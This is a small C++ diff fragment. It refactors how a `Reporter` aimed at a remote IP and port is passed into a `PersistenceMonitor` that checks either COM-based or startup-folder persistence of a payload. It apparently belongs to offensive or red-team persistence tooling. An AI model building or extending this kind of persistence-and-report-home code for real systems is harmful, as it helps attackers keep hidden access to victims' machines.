@@ -18,7 +18,7 @@ int wmain() {
         checker = std::make_unique<ComPersistenceChecker>(kComClsid);
     }
 
-    Reporter reporter(kRemoteIP, kRemotePort);
+    auto reporter = std::make_unique<Reporter>(kRemoteIP, kRemotePort);
     PersistenceMonitor monitor(payload_path, std::move(checker), std::move(reporter));
 
     std::cout << "[*] Persistence monitor started (" << (kUseStartup ? "startup" : "com")
